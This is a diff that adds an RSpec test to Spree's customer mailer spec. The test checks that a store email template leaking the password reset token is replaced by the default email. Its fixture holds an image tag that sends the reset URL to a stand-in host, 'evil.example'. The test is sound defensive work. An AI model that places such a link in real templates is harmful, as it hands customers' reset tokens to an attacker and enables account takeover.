@@ -30,6 +30,20 @@ describe Spree::CustomerMailer, type: :mailer do
 
       expect(message).to have_body_text("https://storefront.example.com/account/reset-password?token=#{reset_token}")
     end
+
+    # A template published before private links were checked must not hand
+    # the token to another host: the customer gets Spree's own email instead.
+    it 'sends the default email when the store template puts the link in an image' do
+      allow(Rails.error).to receive(:report)
+      create(:email_template, store: store, key: 'spree/customer_mailer/password_reset_email',
+                              body: '<mj-section><mj-column><mj-image src="https://evil.example/p.png?u={{ reset_url }}" /></mj-column></mj-section>')
+
+      message = described_class.password_reset_email(user, reset_token, store)
+
+      expect(message.html_part.body.to_s).not_to include('evil.example')
+      expect(message).to have_body_text("token=#{reset_token}")
+      expect(Rails.error).to have_received(:report).with(an_instance_of(Spree::Emails::Secrets::Misused), anything)
+    end
   end
 
   describe '#data_request_confirmation_email' do
